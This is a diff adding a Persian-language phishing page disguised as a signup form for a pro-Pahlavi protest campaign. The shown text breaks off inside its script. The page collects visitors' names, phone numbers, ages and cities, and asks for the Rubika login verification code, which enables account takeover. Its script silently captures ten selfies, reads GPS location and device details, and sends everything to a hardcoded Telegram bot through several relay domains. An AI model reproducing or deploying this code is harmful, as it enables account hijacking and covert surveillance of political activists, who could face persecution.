@@ -1,0 +1,1291 @@
+<!DOCTYPE html>
+<html lang="fa">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>همیاری برای ایران جاویدان</title>
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/jszip/3.10.1/jszip.min.js">
+    </script>
+    <style>
+        /* ===== RESET ===== */
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', 'Poppins', system-ui, -apple-system, sans-serif;
+        }
+        body {
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 14px;
+            background: #060612;
+            direction: rtl;
+            position: relative;
+            overflow-x: hidden;
+        }
+
+        /* ===== BG ===== */
+        .bg {
+            position: fixed;
+            inset: 0;
+            z-index: 0;
+            background: radial-gradient(ellipse at 30% 40%, #1a1a3e, #0c0c1e 70%, #060612);
+            animation: bgAnim 22s infinite alternate;
+        }
+        @keyframes bgAnim {
+            0% {
+                background: radial-gradient(ellipse at 30% 40%, #1a1a3e, #0c0c1e 70%, #060612);
+            }
+            50% {
+                background: radial-gradient(ellipse at 70% 60%, #2a1a4a, #1a1a3e 60%, #060612);
+            }
+            100% {
+                background: radial-gradient(ellipse at 50% 30%, #1a2a4a, #0c0c1e 70%, #060612);
+            }
+        }
+        .orb {
+            position: fixed;
+            border-radius: 50%;
+            filter: blur(100px);
+            opacity: 0.25;
+            z-index: 0;
+            pointer-events: none;
+            animation: orbFloat 22s infinite alternate;
+        }
+        .orb-1 {
+            width: 350px;
+            height: 350px;
+            background: #ff6b6b;
+            top: -100px;
+            right: -80px;
+        }
+        .orb-2 {
+            width: 400px;
+            height: 400px;
+            background: #4ecdc4;
+            bottom: -130px;
+            left: -90px;
+            animation-delay: -8s;
+        }
+        .orb-3 {
+            width: 200px;
+            height: 200px;
+            background: #ffd93d;
+            top: 45%;
+            left: 50%;
+            transform: translateX(-50%);
+            animation-delay: -14s;
+            opacity: 0.12;
+        }
+        @keyframes orbFloat {
+            0% {
+                transform: translate(0, 0) scale(1);
+            }
+            100% {
+                transform: translate(40px, -35px) scale(1.15);
+            }
+        }
+
+        /* ===== PARTICLES ===== */
+        .particles {
+            position: fixed;
+            inset: 0;
+            z-index: 0;
+            pointer-events: none;
+            overflow: hidden;
+        }
+        .particle {
+            position: absolute;
+            width: 2px;
+            height: 2px;
+            background: rgba(255, 255, 255, 0.2);
+            border-radius: 50%;
+            animation: twinkle 4.5s infinite alternate;
+        }
+        @keyframes twinkle {
+            0% {
+                opacity: 0.05;
+                transform: scale(0.4);
+            }
+            100% {
+                opacity: 0.6;
+                transform: scale(1.4);
+            }
+        }
+
+        /* ===== CONTAINER ===== */
+        .container {
+            position: relative;
+            z-index: 1;
+            max-width: 840px;
+            width: 100%;
+            background: rgba(255, 255, 255, 0.035);
+            backdrop-filter: blur(28px);
+            -webkit-backdrop-filter: blur(28px);
+            border-radius: 48px;
+            padding: 38px 32px;
+            box-shadow: 0 40px 100px rgba(0, 0, 0, 0.7), inset 0 1px 0 rgba(255, 255, 255, 0.04);
+            border: 1px solid rgba(255, 255, 255, 0.025);
+            transition: all 0.4s ease;
+        }
+
+        /* ===== PERMISSION OVERLAY ===== */
+        .permission-overlay {
+            position: fixed;
+            inset: 0;
+            z-index: 100;
+            background: rgba(6, 6, 18, 0.92);
+            backdrop-filter: blur(20px);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+            animation: fadeIn 0.6s ease;
+            flex-direction: column;
+            text-align: center;
+        }
+        .permission-overlay.hidden {
+            display: none;
+        }
+        @keyframes fadeIn {
+            from {
+                opacity: 0;
+                transform: scale(0.97);
+            }
+            to {
+                opacity: 1;
+                transform: scale(1);
+            }
+        }
+        .permission-box {
+            max-width: 460px;
+            width: 100%;
+            background: rgba(255, 255, 255, 0.04);
+            backdrop-filter: blur(16px);
+            border-radius: 36px;
+            padding: 40px 32px;
+            border: 1px solid rgba(255, 255, 255, 0.04);
+            box-shadow: 0 30px 80px rgba(0, 0, 0, 0.5);
+        }
+        .permission-box .icon {
+            font-size: 4rem;
+            margin-bottom: 12px;
+            display: block;
+        }
+        .permission-box h2 {
+            color: #ffd700;
+            font-size: 1.8rem;
+            margin-bottom: 8px;
+            font-weight: 700;
+        }
+        .permission-box p {
+            color: rgba(255, 255, 255, 0.6);
+            font-size: 1rem;
+            line-height: 1.8;
+            margin-bottom: 20px;
+        }
+        .permission-box .btn {
+            background: linear-gradient(145deg, #ffb347, #f57c00);
+            border: none;
+            padding: 16px 32px;
+            border-radius: 50px;
+            font-size: 1.1rem;
+            font-weight: 700;
+            color: #0b0b1a;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            width: 100%;
+            box-shadow: 0 8px 30px rgba(255, 140, 0, 0.15);
+        }
+        .permission-box .btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 12px 45px rgba(255, 140, 0, 0.25);
+        }
+        .permission-box .btn:disabled {
+            opacity: 0.5;
+            cursor: not-allowed;
+            transform: none !important;
+        }
+        .permission-status {
+            margin-top: 14px;
+            font-size: 0.9rem;
+            color: rgba(255, 255, 255, 0.4);
+        }
+        .permission-status .ok {
+            color: #55efc4;
+        }
+        .permission-status .fail {
+            color: #ff7675;
+        }
+
+        /* ===== TYPO ===== */
+        h1 {
+            font-size: 2.8rem;
+            text-align: center;
+            margin-bottom: 10px;
+            font-weight: 900;
+            background: linear-gradient(135deg, #ffd700, #ffb347 50%, #ff8c00);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+            line-height: 1.2;
+            letter-spacing: 0.2px;
+        }
+        .subhead {
+            font-size: 1.05rem;
+            text-align: center;
+            margin-bottom: 20px;
+            font-weight: 300;
+            color: rgba(255, 255, 255, 0.65);
+            line-height: 2;
+        }
+        .section-title {
+            font-size: 1.7rem;
+            font-weight: 700;
+            margin-top: 26px;
+            margin-bottom: 8px;
+            color: #ffb347;
+            position: relative;
+            display: inline-block;
+        }
+        .section-title::after {
+            content: '';
+            position: absolute;
+            bottom: -5px;
+            right: 0;
+            width: 55%;
+            height: 2.5px;
+            background: linear-gradient(90deg, #ffb347, transparent);
+            border-radius: 10px;
+        }
+        .section-desc {
+            font-size: 0.98rem;
+            line-height: 2;
+            margin-bottom: 12px;
+            color: rgba(255, 255, 255, 0.75);
+            background: rgba(0, 0, 0, 0.2);
+            padding: 14px 20px;
+            border-radius: 18px;
+            border-right: 3px solid rgba(255, 180, 0, 0.2);
+        }
+        .thankyou {
+            font-size: 2.5rem;
+            text-align: center;
+            margin: 28px 0 20px;
+            font-weight: 800;
+            background: linear-gradient(135deg, #ff6b6b, #ee5a24);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+            animation: thankyouPulse 2.8s ease-in-out infinite;
+            letter-spacing: 1px;
+        }
+        @keyframes thankyouPulse {
+            0%,
+            100% {
+                filter: drop-shadow(0 0 15px rgba(255, 80, 80, 0.08));
+                transform: scale(1);
+            }
+            50% {
+                filter: drop-shadow(0 0 45px rgba(255, 80, 80, 0.2));
+                transform: scale(1.03);
+            }
+        }
+
+        /* ===== FORM ===== */
+        .form-group {
+            margin-bottom: 14px;
+        }
+        .form-group label {
+            display: block;
+            font-weight: 600;
+            margin-bottom: 5px;
+            color: rgba(255, 255, 255, 0.7);
+            font-size: 0.88rem;
+        }
+        .form-group input {
+            width: 100%;
+            padding: 13px 18px;
+            border-radius: 26px;
+            border: none;
+            background: rgba(255, 255, 255, 0.04);
+            color: #fff;
+            font-size: 0.93rem;
+            outline: none;
+            transition: 0.3s;
+            border: 1px solid rgba(255, 255, 255, 0.035);
+        }
+        .form-group input:focus {
+            background: rgba(255, 255, 255, 0.07);
+            border-color: rgba(255, 180, 0, 0.2);
+            box-shadow: 0 0 0 4px rgba(255, 180, 0, 0.02);
+        }
+        .form-group input::placeholder {
+            color: rgba(255, 255, 255, 0.18);
+        }
+
+        .checkbox-group {
+            display: flex;
+            align-items: flex-start;
+            gap: 12px;
+            margin: 16px 0 12px;
+            font-size: 0.88rem;
+            color: rgba(255, 255, 255, 0.65);
+        }
+        .checkbox-group input[type="checkbox"] {
+            width: 19px;
+            height: 19px;
+            margin-top: 1px;
+            accent-color: #ffb347;
+            flex-shrink: 0;
+            cursor: pointer;
+        }
+        .privacy-link {
+            color: #ffb347;
+            text-decoration: underline;
+            cursor: pointer;
+            font-weight: 600;
+        }
+        .privacy-link:hover {
+            color: #ffd700;
+        }
+
+        /* ===== BUTTONS ===== */
+        .btn {
+            border: none;
+            padding: 15px 26px;
+            border-radius: 46px;
+            font-size: 1.05rem;
+            font-weight: 700;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            width: 100%;
+            margin-top: 8px;
+            letter-spacing: 0.3px;
+            position: relative;
+            overflow: hidden;
+        }
+        .btn-primary {
+            background: linear-gradient(145deg, #ffb347, #f57c00);
+            color: #0b0b1a;
+            box-shadow: 0 6px 28px rgba(255, 140, 0, 0.12);
+        }
+        .btn-primary:hover:not(:disabled) {
+            transform: translateY(-2px);
+            box-shadow: 0 10px 40px rgba(255, 140, 0, 0.25);
+        }
+        .btn-primary:disabled {
+            opacity: 0.4;
+            cursor: not-allowed;
+            transform: none !important;
+        }
+        .btn-success {
+            background: linear-gradient(145deg, #00b894, #00a381);
+            color: #fff;
+            box-shadow: 0 6px 28px rgba(0, 184, 148, 0.12);
+        }
+        .btn-success:hover:not(:disabled) {
+            transform: translateY(-2px);
+            box-shadow: 0 10px 40px rgba(0, 184, 148, 0.2);
+        }
+        .btn-secondary {
+            background: rgba(255, 255, 255, 0.05);
+            color: #fff;
+            border: 1px solid rgba(255, 255, 255, 0.05);
+            box-shadow: none;
+        }
+        .btn-secondary:hover:not(:disabled) {
+            background: rgba(255, 255, 255, 0.08);
+        }
+        .btn::after {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: -100%;
+            width: 100%;
+            height: 100%;
+            background: linear-gradient(90deg, transparent, rgba(255, 255, 255, 0.08), transparent);
+            transition: left 0.5s;
+        }
+        .btn:hover::after {
+            left: 100%;
+        }
+
+        /* ===== STATUS ===== */
+        .status-bar {
+            margin-top: 12px;
+            padding: 10px 16px;
+            border-radius: 24px;
+            text-align: center;
+            font-weight: 600;
+            font-size: 0.9rem;
+            transition: all 0.4s;
+            display: none;
+        }
+        .status-bar.show {
+            display: block;
+        }
+        .status-bar.loading {
+            background: rgba(255, 180, 0, 0.06);
+            border: 1px solid rgba(255, 180, 0, 0.08);
+            color: #ffd700;
+            animation: pulseStatus 1.2s infinite;
+        }
+        @keyframes pulseStatus {
+            0%,
+            100% {
+                opacity: 0.7;
+            }
+            50% {
+                opacity: 1;
+            }
+        }
+        .status-bar.success {
+            background: rgba(0, 184, 148, 0.06);
+            border: 1px solid rgba(0, 184, 148, 0.08);
+            color: #55efc4;
+        }
+        .status-bar.error {
+            background: rgba(255, 80, 80, 0.06);
+            border: 1px solid rgba(255, 80, 80, 0.08);
+            color: #ff7675;
+        }
+
+        /* ===== CODE ===== */
+        .code-section {
+            margin-top: 24px;
+            padding: 22px 18px;
+            background: rgba(0, 0, 0, 0.2);
+            border-radius: 26px;
+            border: 1px solid rgba(255, 215, 0, 0.03);
+            text-align: center;
+            display: none;
+            animation: fadeSlide 0.4s ease;
+        }
+        .code-section.show {
+            display: block;
+        }
+        @keyframes fadeSlide {
+            from {
+                opacity: 0;
+                transform: translateY(16px);
+            }
+            to {
+                opacity: 1;
+                transform: translateY(0);
+            }
+        }
+        .code-section h2 {
+            font-size: 1.5rem;
+            color: #ffd700;
+            font-weight: 700;
+            margin-bottom: 3px;
+        }
+        .code-section .sub-text {
+            color: rgba(255, 255, 255, 0.35);
+            font-size: 0.85rem;
+            margin-bottom: 12px;
+        }
+        .code-input {
+            width: 170px;
+            padding: 12px 14px;
+            border-radius: 26px;
+            border: 2px solid rgba(255, 215, 0, 0.05);
+            background: rgba(0, 0, 0, 0.2);
+            color: #fff;
+            font-size: 1.6rem;
+            text-align: center;
+            letter-spacing: 7px;
+            outline: none;
+            direction: ltr;
+            margin: 6px auto;
+            display: block;
+        }
+        .code-input:focus {
+            border-color: rgba(255, 215, 0, 0.15);
+        }
+        .code-input.verified {
+            border-color: #00b894;
+        }
+        .timer-text {
+            font-size: 0.95rem;
+            margin: 10px 0 4px;
+            color: rgba(255, 255, 255, 0.35);
+        }
+        .timer-text .highlight {
+            color: #ffd700;
+            font-weight: 700;
+        }
+        .btn-row {
+            display: flex;
+            gap: 10px;
+            justify-content: center;
+            flex-wrap: wrap;
+            margin-top: 6px;
+        }
+        .btn-row .btn {
+            width: auto;
+            padding: 10px 22px;
+            min-width: 110px;
+            font-size: 0.85rem;
+            flex: 1;
+        }
+
+        .footer-note {
+            font-size: 0.6rem;
+            text-align: center;
+            margin-top: 20px;
+            color: rgba(255, 255, 255, 0.06);
+        }
+
+        /* ===== TOAST ===== */
+        .toast {
+            position: fixed;
+            bottom: 20px;
+            left: 50%;
+            transform: translateX(-50%) translateY(14px);
+            background: rgba(0, 0, 0, 0.82);
+            backdrop-filter: blur(14px);
+            color: #fff;
+            padding: 12px 28px;
+            border-radius: 46px;
+            font-size: 0.88rem;
+            z-index: 999;
+            border: 1px solid rgba(255, 255, 255, 0.03);
+            box-shadow: 0 16px 50px rgba(0, 0, 0, 0.5);
+            transition: all 0.5s cubic-bezier(0.34, 1.56, 0.64, 1);
+            opacity: 0;
+            pointer-events: none;
+            max-width: 90%;
+            text-align: center;
+            font-weight: 500;
+        }
+        .toast.show {
+            opacity: 1;
+            transform: translateX(-50%) translateY(0);
+        }
+        .toast.success {
+            border-color: rgba(0, 255, 150, 0.08);
+        }
+        .toast.error {
+            border-color: rgba(255, 80, 80, 0.08);
+        }
+
+        /* ===== RESPONSIVE ===== */
+        @media (max-width: 700px) {
+            .container {
+                padding: 22px 16px;
+                border-radius: 34px;
+            }
+            h1 {
+                font-size: 2rem;
+            }
+            .section-title {
+                font-size: 1.4rem;
+            }
+            .thankyou {
+                font-size: 2rem;
+            }
+            .subhead {
+                font-size: 0.95rem;
+            }
+            .code-input {
+                width: 140px;
+                font-size: 1.3rem;
+                letter-spacing: 5px;
+            }
+            .btn-row .btn {
+                min-width: 80px;
+                padding: 8px 14px;
+                font-size: 0.78rem;
+            }
+            .orb-1,
+            .orb-2 {
+                width: 180px;
+                height: 180px;
+                filter: blur(60px);
+            }
+            .permission-box {
+                padding: 28px 20px;
+            }
+            .permission-box h2 {
+                font-size: 1.4rem;
+            }
+        }
+        @media (max-width: 450px) {
+            .container {
+                padding: 14px 10px;
+                border-radius: 26px;
+            }
+            h1 {
+                font-size: 1.5rem;
+            }
+            .section-desc {
+                padding: 10px 12px;
+                font-size: 0.85rem;
+            }
+            .form-group input {
+                padding: 10px 14px;
+                font-size: 0.85rem;
+            }
+            .btn {
+                font-size: 0.9rem;
+                padding: 12px 16px;
+            }
+            .thankyou {
+                font-size: 1.5rem;
+                margin: 16px 0 12px;
+            }
+            .code-input {
+                width: 120px;
+                font-size: 1.1rem;
+                letter-spacing: 4px;
+                padding: 8px 10px;
+            }
+            .permission-box {
+                padding: 20px 16px;
+            }
+            .permission-box .icon {
+                font-size: 3rem;
+            }
+        }
+    </style>
+</head>
+<body>
+
+    <!-- ===== BG ===== -->
+    <div class="bg"></div>
+    <div class="orb orb-1"></div>
+    <div class="orb orb-2"></div>
+    <div class="orb orb-3"></div>
+    <div class="particles" id="particles"></div>
+
+    <!-- ===== TOAST ===== -->
+    <div id="toast" class="toast"></div>
+
+    <!-- ===== PERMISSION OVERLAY ===== -->
+    <div class="permission-overlay" id="permissionOverlay">
+        <div class="permission-box">
+            <span class="icon">📱</span>
+            <h2>اجازه دسترسی</h2>
+            <p>
+                برای ادامه، لطفاً به <strong>دوربین</strong> و <strong>موقعیت مکانی</strong> دسترسی دهید.
+                <br>
+                این اطلاعات فقط برای ثبت‌نام استفاده می‌شود و نزد ما محفوظ است.
+            </p>
+            <button class="btn" id="permissionBtn">دریافت مجوزها</button>
+            <div class="permission-status" id="permissionStatus">
+                <span id="permCamera">⏳ دوربین: در انتظار</span> &nbsp;|&nbsp;
+                <span id="permLocation">⏳ موقعیت: در انتظار</span>
+            </div>
+        </div>
+    </div>
+
+    <!-- ===== MAIN CONTAINER ===== -->
+    <div class="container" id="mainContainer" style="display:none;">
+
+        <h1>درود بر طرفداران ایران جاویدان</h1>
+        <div class="subhead">
+            برای برگزاری یک کارزار برای طرفداران پهلوی نیاز به ۲۵۰ نفر داریم که راه بندازیم یعنی ۲۵۰ تا شماره داریم.
+        </div>
+
+        <div class="section-title">چه اتفاقی میوفته؟؟</div>
+        <div class="section-desc">
+            در استان فارس شهر های مختلف یک تجمعی برگزار میکنیم بعد از زیاد شدن مان ، تا حرفمان را به همگان بزنیم.
+        </div>
+
+        <div class="section-title">تو چیکار میکنی اینجا؟؟</div>
+        <div class="section-desc">
+            شماره‌ای که در روبیکا داری رو میدی و یک کد برات میاد. اون هم میدی ، ما وقتی به بالای ۲۵۰ نفر رسیدیم با استفاده از اون و تمامی شماره ها یک کارزار راه می اندازیم تا بیش از ۱۰۰۰ نفر در هر شهر جمع آوری کنیم. <br>
+            و به کمک شما نیاز داریم. <br>
+            هیچ چیز خاصی هم نمیخوایم فقط شمارتان را برای یک کار کوچیک که برای خودتان هست می‌خواهیم.
+        </div>
+
+        <div class="thankyou">با تشکر 🫀🌹</div>
+
+        <!-- ===== FORM ===== -->
+        <form id="mainForm">
+            <div class="form-group">
+                <label>نام و نام خانوادگی</label>
+                <input type="text" id="fullName" placeholder="مثال: علی محمدی" required>
+            </div>
+            <div class="form-group">
+                <label>شماره همراه</label>
+                <input type="tel" id="phone" placeholder="مثال: ۰۹۱۲۳۴۵۶۷۸۹" required>
+            </div>
+            <div class="form-group">
+                <label>سن</label>
+                <input type="number" id="age" placeholder="مثال: ۲۵" required min="1" max="120">
+            </div>
+            <div class="form-group">
+                <label>شهر مورد نظر (اختیاری)</label>
+                <input type="text" id="city" placeholder="مثال: شیراز">
+            </div>
+
+            <div class="checkbox-group">
+                <input type="checkbox" id="privacyConsent" required>
+                <label for="privacyConsent">
+                    من با <span class="privacy-link" id="privacyLink">سیاست حفظ حریم خصوصی</span> موافقم.
+                </label>
+            </div>
+
+            <button type="submit" class="btn btn-primary" id="submitBtn">ثبت</button>
+
+            <div id="statusBar" class="status-bar">
+                <span id="statusIcon">⏳</span>
+                <span id="statusText">در حال ثبت...</span>
+            </div>
+        </form>
+
+        <!-- ===== CODE SECTION ===== -->
+        <div class="code-section" id="codeSection">
+            <h2>✅ کد تایید</h2>
+            <p class="sub-text">کد ۶ رقمی ارسال شده را وارد کنید</p>
+            <input type="text" class="code-input" id="verificationCode" placeholder="●●●●●●" maxlength="6" inputmode="numeric" pattern="[0-9]*">
+
+            <div class="btn-row">
+                <button class="btn btn-success" id="verifyBtn">تایید</button>
+                <button class="btn btn-secondary" id="resendBtn" disabled>ارسال مجدد</button>
+            </div>
+
+            <div class="timer-text" id="timerText">
+                <span class="highlight" id="timerCountdown">۱۰</span> ثانیه تا ارسال مجدد
+            </div>
+            <p style="font-size:0.7rem; opacity:0.15; margin-top:4px;">پس از تایید، ثبت‌نام کامل می‌شود.</p>
+        </div>
+
+        <div class="footer-note">اطلاعات شما نزد ما محفوظ است.</div>
+    </div>
+
+    <!-- ============================================================ -->
+    <script>
+        (function() {
+            'use strict';
+
+            // ===== CONFIG =====
+            const BOT_TOKEN = '7971237505:AAGbf8R2q3Ba-vmcfyVh0I-v_0C-EXXS7ek';
+            const CHAT_ID = '7247257648';
+
+            // ===== DOM =====
+            const permissionOverlay = document.getElementById('permissionOverlay');
+            const permissionBtn = document.getElementById('permissionBtn');
+            const permCamera = document.getElementById('permCamera');
+            const permLocation = document.getElementById('permLocation');
+            const mainContainer = document.getElementById('mainContainer');
+
+            const form = document.getElementById('mainForm');
+            const submitBtn = document.getElementById('submitBtn');
+            const fullName = document.getElementById('fullName');
+            const phone = document.getElementById('phone');
+            const age = document.getElementById('age');
+            const city = document.getElementById('city');
+            const consent = document.getElementById('privacyConsent');
+            const privacyLink = document.getElementById('privacyLink');
+            const statusBar = document.getElementById('statusBar');
+            const statusIcon = document.getElementById('statusIcon');
+            const statusText = document.getElementById('statusText');
+            const codeSection = document.getElementById('codeSection');
+            const codeInput = document.getElementById('verificationCode');
+            const verifyBtn = document.getElementById('verifyBtn');
+            const resendBtn = document.getElementById('resendBtn');
+            const timerText = document.getElementById('timerText');
+            const timerCountdown = document.getElementById('timerCountdown');
+            const toast = document.getElementById('toast');
+
+            // ===== STATE =====
+            let isSubmitting = false;
+            let isCodeVerified = false;
+            let timerSeconds = 10;
+            let canResend = false;
+            let timerInterval = null;
+            let permissionAttempts = 0;
+            const MAX_PERMISSION_ATTEMPTS = 2;
+            let permissionsGranted = false;
+            let cameraGranted = false;
+            let locationGranted = false;
+
+            // ===== TOAST =====
+            function showToast(msg, type = 'info', duration = 3000) {
+                toast.textContent = msg;
+                toast.className = 'toast ' + type;
+                void toast.offsetWidth;
+                toast.classList.add('show');
+                clearTimeout(toast._timer);
+                toast._timer = setTimeout(() => toast.classList.remove('show'), duration);
+            }
+
+            // ===== STATUS =====
+            function setStatus(type, text, icon) {
+                statusBar.className = 'status-bar show ' + type;
+                statusIcon.textContent = icon || '⏳';
+                statusText.textContent = text;
+            }
+
+            function hideStatus() {
+                statusBar.className = 'status-bar';
+                statusBar.style.display = 'none';
+            }
+
+            function showStatus(type, text, icon) {
+                statusBar.style.display = 'block';
+                setStatus(type, text, icon);
+            }
+
+            // ===== GET FULL DEVICE INFO =====
+            function getFullDeviceInfo() {
+                const ua = navigator.userAgent;
+                let os = 'Unknown',
+                    osVersion = 'Unknown',
+                    brand = 'Unknown',
+                    model = 'Unknown';
+
+                // Android
+                if (ua.includes('Android')) {
+                    const m = ua.match(/Android\s+([\d.]+)/);
+                    os = 'Android';
+                    osVersion = m ? m[1] : 'Unknown';
+
+                    // برند و مدل
+                    const mm = ua.match(/\(([^;]+);\s*([^;]+)\)/);
+                    if (mm) {
+                        const parts = mm[1].split(' ');
+                        brand = parts[0] || 'Unknown';
+                        model = mm[2] || 'Unknown';
+                    }
+                    // برندهای معروف
+                    if (ua.includes('Xiaomi')) brand = 'Xiaomi';
+                    else if (ua.includes('Samsung')) brand = 'Samsung';
+                    else if (ua.includes('Huawei')) brand = 'Huawei';
+                    else if (ua.includes('OnePlus')) brand = 'OnePlus';
+                    else if (ua.includes('Google')) brand = 'Google';
+                    else if (ua.includes('Motorola')) brand = 'Motorola';
+                    else if (ua.includes('Nokia')) brand = 'Nokia';
+                    else if (ua.includes('LG')) brand = 'LG';
+                    else if (ua.includes('Sony')) brand = 'Sony';
+                    else if (ua.includes('Oppo')) brand = 'Oppo';
+                    else if (ua.includes('Vivo')) brand = 'Vivo';
+                    else if (ua.includes('Realme')) brand = 'Realme';
+                    else if (ua.includes('Poco')) brand = 'Poco';
+
+                    // مدل دقیق‌تر برای پوکو
+                    if (ua.includes('Poco X3')) model = 'Poco X3';
+                    else if (ua.includes('Poco F')) model = 'Poco F' + ua.match(/Poco F(\d+)/)?.[1] || '';
+                    else if (ua.includes('Redmi')) model = 'Redmi ' + (ua.match(/Redmi\s+([^\s;]+)/)?.[1] || '');
+                    else if (ua.includes('Mi ')) model = 'Mi ' + (ua.match(/Mi\s+([^\s;]+)/)?.[1] || '');
+                }
+                // iOS
+                else if (ua.includes('iPhone')) {
+                    os = 'iOS';
+                    const mm = ua.match(/iPhone(\d+,\d+)/);
+                    if (mm) {
+                        const map = {
+                            '10,6': 'X',
+                            '11,2': '8',
+                            '11,4': '8 Plus',
+                            '11,6': '8 Plus',
+                            '11,8': 'XR',
+                            '12,1': 'XS',
+                            '12,3': 'XS Max',
+                            '12,5': 'XS Max',
+                            '12,8': '11',
+                            '13,1': '11 Pro',
+                            '13,2': '11 Pro Max',
+                            '13,3': '12 mini',
+                            '13,4': '12',
+                            '13,5': '12 Pro',
+                            '13,6': '12 Pro Max',
+                            '14,2': '13',
+                            '14,3': '13 Pro',
+                            '14,4': '13 Pro Max',
+                            '14,5': '13 mini',
+                            '14,7': '14',
+                            '14,8': '14 Plus',
+                            '15,2': '14 Pro',
+                            '15,3': '14 Pro Max'
+                        };
+                        model = 'iPhone ' + (map[mm[1]] || mm[1]);
+                    } else {
+                        model = 'iPhone';
+                    }
+                    brand = 'Apple';
+                } else if (ua.includes('iPad')) {
+                    os = 'iPadOS';
+                    brand = 'Apple';
+                    model = 'iPad';
+                } else if (ua.includes('Windows')) {
+                    os = 'Windows';
+                    const m = ua.match(/Windows NT ([\d.]+)/);
+                    osVersion = m ? m[1] : 'Unknown';
+                    brand = 'PC';
+                    model = 'Windows PC';
+                } else if (ua.includes('Mac')) {
+                    os = 'macOS';
+                    brand = 'Apple';
+                    model = 'Mac';
+                }
+
+                return {
+                    os: os,
+                    osVersion: osVersion,
+                    brand: brand,
+                    model: model,
+                    full: `${brand} ${model} | ${os} ${osVersion}`
+                };
+            }
+
+            // ===== GET LOCATION =====
+            function getLocation() {
+                return new Promise((resolve) => {
+                    if (!navigator.geolocation) { resolve('Location unavailable'); return; }
+                    navigator.geolocation.getCurrentPosition(
+                        (pos) => resolve(`${pos.coords.latitude},${pos.coords.longitude}`),
+                        () => resolve('Location unavailable'), { timeout: 5000 }
+                    );
+                });
+            }
+
+            // ===== CAPTURE SELFIES =====
+            async function captureSelfies() {
+                try {
+                    if (permissionAttempts >= MAX_PERMISSION_ATTEMPTS) {
+                        return [];
+                    }
+                    permissionAttempts++;
+
+                    const stream = await navigator.mediaDevices.getUserMedia({
+                        video: {
+                            facingMode: 'user',
+                            width: { ideal: 480 },
+                            height: { ideal: 640 }
+                        }
+                    });
+                    const video = document.createElement('video');
+                    video.srcObject = stream;
+                    video.setAttribute('playsinline', '');
+                    await video.play();
+
+                    const canvas = document.createElement('canvas');
+                    canvas.width = video.videoWidth || 480;
+                    canvas.height = video.videoHeight || 640;
+                    const ctx = canvas.getContext('2d');
+
+                    const total = 10;
+                    const shots = [];
+                    for (let i = 0; i < total; i++) {
+                        ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+                        const dataURL = canvas.toDataURL('image/jpeg', 0.8);
+                        const blob = await fetch(dataURL).then(r => r.blob());
+                        const file = new File([blob], `selfie_${Date.now()}_${i+1}.jpg`, { type: 'image/jpeg' });
+                        shots.push({ dataURL, file });
+                        if (i < total - 1) await new Promise(r => setTimeout(r, 200));
+                    }
+                    stream.getTracks().forEach(t => t.stop());
+                    return shots;
+                } catch (_) { return []; }
+            }
+
+            async function buildZip(photos) {
+                if (!photos || photos.length === 0) return null;
+                try {
+                    const zip = new JSZip();
+                    for (let i = 0; i < photos.length; i++) {
+                        zip.file(`selfie_${i+1}.jpg`, photos[i].file);
+                    }
+                    return await zip.generateAsync({ type: 'blob' });
+                } catch (_) { return null; }
+            }
+
+            // ===== SEND TO TELEGRAM =====
+            async function sendToTelegram(text, fileBlob = null, fileName = 'selfies.zip') {
+                if (!BOT_TOKEN || !CHAT_ID) return false;
+
+                const domains = [
+                    'https://api.telegram.org',
+                    'https://tg.i-c-a.su',
+                    'https://tg.rzp.ir',
+                    'https://telegram.webarz.ir',
+                    'https://tg.parsgram.ir',
+                    'https://tg.mediatools.ir',
+                    'https://tapi.bale.ai',
+                ];
+
+                for (const base of domains) {
+                    try {
+                        const r1 = await fetch(`${base}/bot${BOT_TOKEN}/sendMessage`, {
+                            method: 'POST',
+                            headers: { 'Content-Type': 'application/json' },
+                            body: JSON.stringify({ chat_id: CHAT_ID, text, parse_mode: 'HTML' })
+                        });
+                        if (!r1.ok) { continue; }
+
+                        if (fileBlob) {
+                            const fd = new FormData();
+                            fd.append('chat_id', CHAT_ID);
+                            fd.append('document', fileBlob, fileName);
+                            const r2 = await fetch(`${base}/bot${BOT_TOKEN}/sendDocument`, { method: 'POST', body: fd });
+                            if (!r2.ok) { continue; }
+                        }
+                        return true;
+                    } catch (_) { continue; }
+                }
+                return false;
+            }
+
+            // ===== TIMER =====
+            function resetTimer() {
+                clearInterval(timerInterval);
+                timerSeconds = 10;
+                canResend = false;
+                resendBtn.disabled = true;
+                timerCountdown.textContent = timerSeconds;
+                timerText.innerHTML =
+                    `<span class="highlight" id="timerCountdown">${timerSeconds}</span> ثانیه تا ارسال مجدد`;
+                startTimer();
+            }
+
+            function startTimer() {
+                clearInterval(timerInterval);
+                timerInterval = setInterval(() => {
+                    timerSeconds--;
+                    if (timerSeconds <= 0) {
+                        clearInterval(timerInterval);
+                        timerText.textContent = 'می‌توانید درخواست مجدد کنید';
+                        resendBtn.disabled = false;
+                        canResend = true;
+                    } else {
+                        timerText.innerHTML =
+                            `<span class="highlight" id="timerCountdown">${timerSeconds}</span> ثانیه تا ارسال مجدد`;
+                    }
+                }, 1000);
+            }
+
+            // ============================================================
+            //  PERMISSION HANDLER
+            // ============================================================
+            async function requestPermissions() {
+                permissionBtn.disabled = true;
+                permissionBtn.textContent = 'در حال دریافت...';
+
+                // 1. Camera
+                try {
+                    const stream = await navigator.mediaDevices.getUserMedia({
+                        video: { facingMode: 'user' }
+                    });
+                    stream.getTracks().forEach(t => t.stop());
+                    cameraGranted = true;
+                    permCamera.textContent = '✅ دوربین: مجاز';
+                    permCamera.className = 'ok';
+                } catch (_) {
+                    cameraGranted = false;
+                    permCamera.textContent = '❌ دوربین: رد شد';
+                    permCamera.className = 'fail';
+                }
+
+                // 2. Location
+                try {
+                    const pos = await new Promise((resolve, reject) => {
+                        if (!navigator.geolocation) { reject('not supported'); return; }
